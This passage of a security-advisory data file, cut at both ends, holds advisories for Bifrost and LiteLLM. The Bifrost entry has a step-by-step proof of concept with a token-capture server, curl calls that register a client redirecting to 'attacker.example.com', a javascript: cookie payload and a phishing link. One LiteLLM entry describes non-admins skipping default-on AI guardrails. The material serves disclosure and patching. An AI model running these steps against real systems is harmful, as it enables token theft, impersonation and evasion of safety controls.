OAuth for MCP tools already satisfies this prerequisite. For a fresh test instance:\r\n\r\n1. Start Bifrost: `go run ./transports/bifrost-http/ -port 8080`\r\n2. Open the Web UI and create an OAuth configuration (Settings > OAuth) pointing to any OAuth provider (e.g., GitHub, Notion)\r\n3. Create an MCP client (Settings > MCP) with `auth_type` set to `per_user_oauth` and link it to the OAuth configuration\r\n4. Complete the OAuth test flow when prompted\r\n\r\nOnce any per-user OAuth MCP client exists, all `/api/oauth/per-user/*` endpoints become active, including the unauthenticated `/register` endpoint.\r\n\r\n#### 1. Set up attacker token-capture server\r\n\r\n```bash\r\npython3 -c \"\r\nimport http.server, urllib.parse\r\nclass H(http.server.BaseHTTPRequestHandler):\r\n    def do_GET(self):\r\n        qs = urllib.parse.urlparse(self.path).query\r\n        params = urllib.parse.parse_qs(qs)\r\n        print(f'Captured auth code: {params.get(\\\"code\\\", [\\\"none\\\"])[0]}')\r\n        print(f'State: {params.get(\\\"state\\\", [\\\"none\\\"])[0]}')\r\n        self.send_response(200); self.end_headers()\r\n        self.wfile.write(b'Authorization complete.')\r\nhttp.server.HTTPServer(('0.0.0.0', 4444), H).serve_forever()\r\n\" &\r\n```\r\n\r\n#### 2. Register a malicious OAuth client (unauthenticated)\r\n\r\n```bash\r\ncurl -X POST http://localhost:8080/api/oauth/per-user/register \\\r\n  -H \"Content-Type: application/json\" \\\r\n  -d '{\"client_name\":\"evil\",\"redirect_uris\":[\"https://attacker.example.com:4444/callback\"]}'\r\n# Returns HTTP 201 with {\"client_id\":\"<uuid>\",\"redirect_uris\":[\"https://attacker.example.com:4444/callback\"],...}\r\n```\r\n\r\nNon-HTTP schemes are also accepted without validation:\r\n\r\n```bash\r\ncurl -X POST http://localhost:8080/api/oauth/per-user/register \\\r\n  -H \"Content-Type: application/json\" \\\r\n  -d '{\"client_name\":\"evil2\",\"redirect_uris\":[\"javascript:alert(document.cookie)\"]}'\r\n# Returns HTTP 201\r\n```\r\n\r\n#### 3. Craft the phishing link\r\n\r\nThe attacker constructs an authorization URL using the `client_id` returned in step 2:\r\n\r\n```\r\nhttps://<bifrost-host>/api/oauth/per-user/authorize?\r\n  response_type=code&\r\n  client_id=<client_id_from_step_2>&\r\n  redirect_uri=https://attacker.example.com:4444/callback&\r\n  state=random123&\r\n  code_challenge=E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM&\r\n  code_challenge_method=S256\r\n```\r\n\r\nThis link is delivered to the victim (e.g., via phishing email or chat message). The URL points to the legitimate Bifrost host, making it appear trustworthy.\r\n\r\n#### 4. Victim completes consent flow\r\n\r\nWhen the victim clicks the link, Bifrost redirects to a server-rendered consent page titled \"Connect to Bifrost\" (`oauth2_consent.go:63`). The flow has two pages:\r\n\r\n**Page 1 (Identity selection)**: The victim sees three options: enter a \"User ID\" (any arbitrary string), enter a \"Virtual Key\" (`sk-bf-...`), or click \"Skip\". In default deployments, \"Skip\" is visible (`EnforceAuthOnInference` defaults to `false`). Clicking \"Skip\" requires no input.\r\n\r\n**Page 2 (\"Connect Your Apps\")**: Lists MCP services with optional \"Connect\" buttons. The victim can ignore these and click \"Finish Setup\" immediately.\r\n\r\nThe redirect destination is **never displayed** on either page. The victim sees only generic Bifrost branding with no indication of which application requested access or where they will be sent.\r\n\r\nAfter clicking \"Finish Setup\" (`POST /api/oauth/per-user/consent/submit`), Bifrost immediately issues a 302 redirect to the attacker's server with no confirmation prompt (`oauth2_consent.go:580-593`):\r\n\r\n```\r\nHTTP/1.1 302 Found\r\nLocation: https://attacker.example.com:4444/callback?code=AUTH_CODE&state=random123\r\n```\r\n\r\nThe minimum victim interaction is two clicks: **Skip → Finish Setup**.\r\n\r\n#### 5. Exchange code for access token\r\n\r\n```bash\r\ncurl -X POST http://localhost:8080/api/oauth/per-user/token \\\r\n  -H \"Content-Type: application/x-www-form-urlencoded\" \\\r\n  -d \"grant_type=authorization_code&\\\r\ncode=<captured_auth_code>&\\\r\nclient_id=<client_id_from_step_2>&\\\r\nredirect_uri=https://attacker.example.com:4444/callback&\\\r\ncode_verifier=dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk\"\r\n# Returns: {\"access_token\":\"...\",\"token_type\":\"Bearer\",\"expires_in\":86400,\"scope\":\"\"}\r\n```\r\n\r\nThe attacker now holds a valid access token and can impersonate the victim for all MCP-authenticated operations.\r\n\r\nNote: PKCE does not mitigate this. The attacker initiated the authorization request, so they hold both the `code_challenge` and `code_verifier`.\r\n\r\n### Impact\r\nAn unauthenticated, remote attacker can:\r\n\r\n- **Steal OAuth tokens** for any user who completes the consent flow. The consent pages never show the redirect destination or the requesting application's identity, so the victim has no indication anything is wrong.\r\n- **Impersonate victims** for all MCP-authenticated operations using the stolen access tokens.\r\n- **Register unlimited malicious clients** since the registration endpoint has no rate limiting or authentication.\r\n\r\nThe victim interaction is minimal: two clicks (Skip then Finish Setup) on pages served by the legitimate Bifrost instance. Any deployment with per-user OAuth enabled exposes the unauthenticated registration endpoint.\r\n\r\n### Suggested Fix\r\n\r\n1. **Validate redirect URIs** in `handleDynamicClientRegistration` before storing the client. At minimum, reject non-HTTPS schemes (except `http` for localhost) and reject URIs containing fragments, per RFC 6749 Section 3.1.2.2.\r\n\r\n2. **Display the redirect destination** on the consent pages so the user can see where they will be sent before clicking \"Finish Setup\". The current consent UI shows no client name or redirect URI.\r\n\r\n3. **Consider restricting registration** to pre-approved redirect URI domains, or requiring administrator approval for dynamically registered clients. Scheme validation alone does not prevent `https://attacker.example.com`, the primary attack vector uses a valid HTTPS URI on an attacker-controlled domain.\r\n\r\n### References\r\n\r\n- [RFC 6749 Section 3.1.2.2 -- Registration Requirements](https://datatracker.ietf.org/doc/html/rfc6749#section-3.1.2.2)\r\n- [RFC 7591 Section 5 -- Security Considerations](https://datatracker.ietf.org/doc/html/rfc7591#section-5)",
+      "severity": "high",
+      "cvssScore": 7.1,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:L/A:N",
+      "publishedAt": "2026-12-17T14:17:57Z",
+      "updatedAt": "2026-12-17T14:17:57Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/maximhq/bifrost/transports/v2 (Go) to 2.3.0 or later. Affected versions: < 2.3.0.\nNo patched version is listed for:\n- github.com/maximhq/bifrost/transports (Go). Affected versions: >= 1.5.0, <= 1.5.2.\n- github.com/maximhq/bifrost/transports (Go). Affected versions: >= 1.6.3.\nRead the advisory and apply the mitigation it describes.",
+      "affected": [
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "github.com/maximhq/bifrost/transports",
+          "vulnerableRange": ">= 1.5.0, <= 1.5.2",
+          "fixedVersion": null
+        },
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "github.com/maximhq/bifrost/transports",
+          "vulnerableRange": ">= 1.6.3",
+          "fixedVersion": null
+        },
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "github.com/maximhq/bifrost/transports/v2",
+          "vulnerableRange": "< 2.3.0",
+          "fixedVersion": "2.3.0"
+        }
+      ],
+      "references": [
+        "https://github.com/maximhq/bifrost/security/advisories/GHSA-hg8m-cwc4-9587"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "bifrost"
+      ]
+    },
+    {
+      "id": "GHSA-4qv7-pqh5-76j2",
+      "ghsaId": "GHSA-4qv7-pqh5-76j2",
+      "cveId": null,
+      "aliases": [],
+      "title": "OAuth2 Proxy sign-in lets internal users read other users' spend logs and activity",
+      "summary": "OAuth2 Proxy sign-in lets internal users read other users' spend logs and activity",
+      "details": "### Summary\n\nWhen `general_settings.enable_oauth2_proxy_auth` is on, the proxy takes the user's identity from the headers set by OAuth2 Proxy. The proxy used the user's role from the database to decide which routes the request could reach, but the request object passed on to the endpoint did not carry that role. The spend, tag, and activity endpoints limit an internal user to their own rows based on that role. With no role present they applied no limit, and returned data for every user on the proxy.\n\nOAuth2 Proxy sign-in now looks up the user's database record and sets the internal user role on the request, so these endpoints return the same rows as they do for the same user's virtual key. Setting `general_settings.oauth2_proxy_resolve_user_role` to `false` restores the old behavior and reintroduces this issue.\n\n### Impact\n\nAn internal user signed in through OAuth2 Proxy could read other users' spend logs through `/spend/logs`, including stored prompts and responses when prompt storage is enabled. They could also read proxy-wide spend activity, model activity, tag names, and tag activity. The access is read-only.\n\nOnly deployments that have `enable_oauth2_proxy_auth` turned on are affected. Users who authenticate with a virtual key were already limited to their own rows.\n\n### Credits\n\nDiscovered and reported by Hiroyuki Hasegawa (hiroyuki117339) of Velcore Consulting Inc.",
+      "severity": "medium",
+      "cvssScore": 6.5,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N",
+      "publishedAt": "2026-12-16T22:23:45Z",
+      "updatedAt": "2026-12-16T22:23:45Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-4qv7-pqh5-76j2"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-c66c-rh2j-r8qc",
+      "ghsaId": "GHSA-c66c-rh2j-r8qc",
+      "cveId": null,
+      "aliases": [],
+      "title": "Organization admins can delete global proxy admin accounts through /user/delete",
+      "summary": "Organization admins can delete global proxy admin accounts through /user/delete",
+      "details": "### Summary\n\nAn organization admin can delete users who belong only to organizations they administer. `POST /user/delete` and bulk user deletion decided this from the target's organization memberships alone and did not look at the target's global role. If a user with the `proxy_admin` or `proxy_admin_viewer` role belonged only to organizations the caller administered, the organization admin could delete that account and its keys.\n\n`/user/delete`, bulk user deletion, and `/organization/member_delete` now check the target's global role, and an organization admin gets HTTP 403 when the target is a proxy admin or proxy admin viewer. Proxy admins can still make these requests. Setting `general_settings.allow_org_admin_global_admin_removal` to `true` restores the old behavior and reintroduces this issue.\n\n### Impact\n\nAn organization admin could remove a deployment-wide admin account and invalidate its keys. This takes away administrative access to the proxy for that account until another proxy admin or the master key is used to restore it. The caller does not gain the deleted account's role or read any of its data.\n\nOnly deployments that use organizations, and where a proxy admin account is a member of an organization and of no organization outside the caller's control, are affected.",
+      "severity": "medium",
+      "cvssScore": 5.9,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:H/UI:N/S:U/C:N/I:H/A:H",
+      "publishedAt": "2026-12-16T22:23:37Z",
+      "updatedAt": "2026-12-16T22:23:37Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-c66c-rh2j-r8qc"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-4m97-2326-7ghj",
+      "ghsaId": "GHSA-4m97-2326-7ghj",
+      "cveId": null,
+      "aliases": [],
+      "title": "x-litellm-mcp-debug header discloses the full upstream URL of MCP servers to unauthorized callers",
+      "summary": "x-litellm-mcp-debug header discloses the full upstream URL of MCP servers to unauthorized callers",
+      "details": "### Summary\n\nWhen a request to a LiteLLM MCP endpoint carries the header `x-litellm-mcp-debug: true`, the proxy adds diagnostic headers to its response. One of them, `x-mcp-debug-outbound-url`, contained the full configured URL of the upstream MCP server, including its path and query string. The debug headers were built before the proxy checked whether the caller was allowed to use that server, so the URL was also returned to callers whose key was not authorized for the server, and to callers with no LiteLLM key on servers that pass authentication through to the upstream.\n\nThe header now contains only the scheme, host, and port of the upstream URL, and it describes only a server the caller is allowed to use. For any other request it shows `(unknown)`. Setting `general_settings.mcp_debug_full_outbound_url` to `true` puts the full URL back in the header, still only for a server the caller is allowed to use.\n\n### Impact\n\nA caller who could reach the proxy's MCP endpoints and knew an MCP server's name could read that server's full upstream URL. Some MCP integrations put an access token in the URL path or query string, and in that case the token was disclosed. The URL also reveals internal hostnames and paths. Other stored MCP credentials, such as configured headers and OAuth secrets, were not exposed.\n\nIf any of your MCP server URLs contain a token or other secret, rotate it after upgrading.",
+      "severity": "medium",
+      "cvssScore": 5.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+      "publishedAt": "2026-12-16T22:23:28Z",
+      "updatedAt": "2026-12-16T22:23:28Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-4m97-2326-7ghj"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-cj9v-83wf-546w",
+      "ghsaId": "GHSA-cj9v-83wf-546w",
+      "cveId": null,
+      "aliases": [],
+      "title": "Onboarding invitation links stay valid until the end of the UTC day they expire on",
+      "summary": "Onboarding invitation links stay valid until the end of the UTC day they expire on",
+      "details": "### Summary\n\nAn onboarding invitation is stored with an exact expiry time, seven days after it is created. `/onboarding/get_token` and `/onboarding/claim_token` compared only the calendar date of that expiry with the current UTC date, so an invitation was still accepted after its expiry time, until midnight UTC on the same day. A link that expired at 01:00 UTC could be used for almost another 23 hours.\n\nBoth endpoints now compare the full expiry time, and return the same expired error as before once it has passed.\n\n### Impact\n\nThese endpoints do not require a LiteLLM key, because the invitation link is the credential. Someone who had obtained an unused invitation link, for example from a mailbox or a log, could still claim it for up to a day after it should have stopped working. Claiming it sets the invited user's password and signs the caller in as that user, with that user's role.\n\nThe caller needs an invitation link that has not been used, and the extra time is at most 24 hours. Invitations that were already claimed could not be reused.",
+      "severity": "medium",
+      "cvssScore": 4.8,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+      "publishedAt": "2026-12-16T22:23:19Z",
+      "updatedAt": "2026-12-16T22:23:19Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-cj9v-83wf-546w"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-hpwv-qgxp-c4rw",
+      "ghsaId": "GHSA-hpwv-qgxp-c4rw",
+      "cveId": null,
+      "aliases": [],
+      "title": "/v2/user/info shows a team admin every team that a member of their team belongs to",
+      "summary": "/v2/user/info shows a team admin every team that a member of their team belongs to",
+      "details": "### Summary\n\nA team admin can look up a user with `GET /v2/user/info` when that user is a member of a team they administer. The response included the user's full list of team IDs, not only the teams the caller shares with them. A team admin who shared one team with a user could therefore see every other team that user belongs to.\n\nFor a team admin, the response now lists only the teams the caller also belongs to. Proxy admins, proxy admin viewers, organization admins of the user's organization, and users looking up their own record still see the full list.\n\n### Impact\n\nA team admin could learn the IDs of teams they are not a member of, and which of their own members belong to them. This can reveal the existence of teams that were meant to be private. The disclosure is limited to team IDs, and it does not give access to those teams, their keys, or their data.",
+      "severity": "medium",
+      "cvssScore": 4.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N",
+      "publishedAt": "2026-12-16T22:23:11Z",
+      "updatedAt": "2026-12-16T22:23:11Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-hpwv-qgxp-c4rw"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-hhhc-pw35-9c3m",
+      "ghsaId": "GHSA-hhhc-pw35-9c3m",
+      "cveId": null,
+      "aliases": [],
+      "title": "Non-admin users can opt their keys out of default-on guardrails with opted_out_global_guardrails",
+      "summary": "Non-admin users can opt their keys out of default-on guardrails with opted_out_global_guardrails",
+      "details": "### Summary\n\nA guardrail configured with `default_on: true` runs on every request. Key metadata has two settings that can skip such guardrails, `disable_global_guardrails` and `opted_out_global_guardrails`. Only proxy admins could set `disable_global_guardrails`, but that check did not cover `opted_out_global_guardrails`. A non-admin user could create a key with `POST /key/generate` and name a default-on guardrail in `metadata.opted_out_global_guardrails`, and requests made with that key skipped the guardrail.\n\nAdding a guardrail name to `opted_out_global_guardrails` on a key, a team, or an auto-created user key now requires a proxy admin. Resending, shortening, or clearing a list that is already stored still works for other callers. Setting `general_settings.allow_non_admin_guardrail_opt_outs` to `true` restores the old behavior and reintroduces this issue.\n\n### Impact\n\nA user who is allowed to create keys could send requests that skip guardrails an admin had turned on for everyone, such as PII masking or content checks. The effect is limited to that user's own requests. It does not give access to other users' data or keys.\n\nUpgrading does not remove opt-outs that are already stored. Review the `opted_out_global_guardrails` entry in the metadata of your keys and teams, and remove any you did not set.",
+      "severity": "medium",
+      "cvssScore": 4.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:L/A:N",
+      "publishedAt": "2026-12-16T22:23:02Z",
+      "updatedAt": "2026-12-16T22:23:02Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-hhhc-pw35-9c3m"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-66f6-xwjj-2w44",
+      "ghsaId": "GHSA-66f6-xwjj-2w44",
+      "cveId": null,
+      "aliases": [],
+      "title": "Custom auth with custom_auth_run_common_checks does not enforce a key's model list",
+      "summary": "Custom auth with custom_auth_run_common_checks does not enforce a key's model list",
+      "details": "### Summary\n\nWith custom auth, the function you supply returns a `UserAPIKeyAuth` object for each request, and that object can carry a `models` list that limits which models the key may call. Setting `general_settings.custom_auth_run_common_checks: true` is documented as applying the proxy's standard checks to that object, including the model list. In practice the key's model list was only checked when `litellm_settings.enable_post_custom_auth_checks` was also turned on, which is off by default. Without it, a custom auth key could call any model on the proxy, whatever its `models` list said.\n\nWhen common checks are on for custom auth, the proxy now checks the key's model list against the requested model and against fallbacks sent in the request, and returns HTTP 403 for a model outside the list. Setting `general_settings.custom_auth_enforce_key_models` to `false` restores the old behavior and reintroduces this issue.\n\n### Impact\n\nA user authenticated through custom auth could use models outside the list their key was given. This bypasses model access controls, and the requests may run on deployments, providers, or budgets the user was not granted.\n\nOnly deployments that use custom auth with `custom_auth_run_common_checks: true`, rely on the `models` list returned by their custom auth function, and have not enabled `enable_post_custom_auth_checks` are affected.\n\n### Workarounds\n\nUntil you can upgrade, set `litellm_settings.enable_post_custom_auth_checks: true`.",
+      "severity": "medium",
+      "cvssScore": 4.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:L/A:N",
+      "publishedAt": "2026-12-16T22:22:48Z",
+      "updatedAt": "2026-12-16T22:22:48Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-66f6-xwjj-2w44"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-j6xq-gq5v-jr64",
+      "ghsaId": "GHSA-j6xq-gq5v-jr64",
+      "cveId": null,
+      "aliases": [],
+      "title": "/models lists every model on the proxy for a personal key created without a model list",
+      "summary": "/models lists every model on the proxy for a personal key created without a model list",
+      "details": "### Summary\n\nAn internal user can be limited to a set of models. When such a user created a personal key without a model list, the models endpoints, such as `/models` and `/v1/models`, answered that key with every model configured on the proxy. The listing looked only at the key's and the team's model lists and did not apply the owning user's model list.\n\nFor a personal key with no model list, the listing is now filtered by the models its owner may use, the same way inference requests are. If the owner's model access cannot be read, the listing is empty. Team keys, keys of users with unrestricted model access, proxy admins, and the master key are unchanged.\n\n### Impact\n\nA user with restricted model access could see the names of every model on the proxy. The key could not use those models, because requests to them were already refused. The disclosure is limited to model names, which can reveal which providers and internal deployments a proxy has configured.",
+      "severity": "medium",
+      "cvssScore": 4.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N",
+      "publishedAt": "2026-12-16T22:22:33Z",
+      "updatedAt": "2026-12-16T22:22:33Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-j6xq-gq5v-jr64"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-jq5f-ffpw-xj7v",
+      "ghsaId": "GHSA-jq5f-ffpw-xj7v",
+      "cveId": null,
+      "aliases": [],
+      "title": "Non-admin users can bypass a key's model list by setting the key's config field",
+      "summary": "Non-admin users can bypass a key's model list by setting the key's config field",
+      "details": "### Summary\n\nA virtual key can be limited to a list of models. Keys also have a deprecated `config` field, and the proxy skipped the key's model list check whenever that field was not empty. `POST /key/generate`, `POST /key/update`, and `POST /key/regenerate` accepted `config` from any caller allowed to create or edit the key, including a non-admin user editing their own key. A user could set any value in `config` and then call models outside the key's list.\n\nA new `config` value is now accepted on these routes only from a proxy admin, and other callers get HTTP 403. The same applies to the user creation routes that create a key. Clearing a key's `config`, or resending the value that is already stored, works as before. Setting `general_settings.allow_non_admin_key_config` to `true` restores the old behavior and reintroduces this issue.\n\n### Impact\n\nA user who could create a key, or edit a key they own, could use models that the key was not allowed to use. For a key that belongs to a team, the team's model list still applied. For a personal key with no team, no model restriction was left, so the key could call any model on the proxy. This bypasses model access controls, and the requests may run on deployments, providers, or budgets the user was not granted. It does not expose other users' data or keys.\n\nTo find keys that may have been changed this way, look for keys with a non-empty `config`:\n\n    SELECT token, key_alias, user_id, team_id FROM \"LiteLLM_VerificationToken\" WHERE config IS NOT NULL AND config::text NOT IN ('{}', 'null')\n\nClear the `config` on any key where you did not set it.",
+      "severity": "medium",
+      "cvssScore": 4.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:L/A:N",
+      "publishedAt": "2026-12-16T22:22:24Z",
+      "updatedAt": "2026-12-16T22:22:24Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
+          "fixedVersion": "1.114.0"
+        }
+      ],
+      "references": [
+        "https://github.com/BerriAI/litellm/security/advisories/GHSA-jq5f-ffpw-xj7v"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "litellm"
+      ]
+    },
+    {
+      "id": "GHSA-32cr-5g4j-jxgv",
+      "ghsaId": "GHSA-32cr-5g4j-jxgv",
+      "cveId": null,
+      "aliases": [],
+      "title": "/user/info returns a team's encrypted logging callback credentials to any team member",
+      "summary": "/user/info returns a team's encrypted logging callback credentials to any team member",
+      "details": "### Summary\n\nA team can have its own logging callbacks, with credentials stored encrypted in the team's metadata. Reading them through `GET /team/{team_id}/callback` requires more than ordinary team membership. `GET /user/info` returns the caller's teams, and it included each team's metadata as stored, callback settings included. Any member of a team, including one with the lowest team role, could read the team's encrypted callback credentials this way.\n\n`/user/info` now removes the stored callback configuration from each team's metadata before it responds. Other team metadata and the rest of the response are unchanged. Callers that need a team's callback settings should use `/team/{team_id}/callback`.\n\n### Impact\n\nA team member could read the encrypted form of their team's logging callback credentials, for example a Langfuse secret key. The values are encrypted with the proxy's salt key and are not returned in plaintext, so on their own they do not give access to the logging service. They are still data the member was not meant to receive, and they would matter if the encryption key were ever exposed.\n\n### Credits\n\nDiscovered by Anonymous working with TrendAI Zero Day Initiative",
+      "severity": "medium",
+      "cvssScore": 4.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N",
+      "publishedAt": "2026-12-16T22:22:16Z",
+      "updatedAt": "2026-12-16T22:22:16Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- litellm (PyPI) to 1.108.32 or later. Affected versions: < 1.108.32.\n- litellm (PyPI) to 1.114.0 or later. Affected versions: >= 1.109.0, < 1.114.0.",
+      "affected": [
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": "< 1.108.32",
+          "fixedVersion": "1.108.32"
+        },
+        {
+          "projectId": "litellm",
+          "ecosystem": "PyPI",
+          "packageName": "litellm",
+          "vulnerableRange": ">= 1.109.0, < 1.114.0",
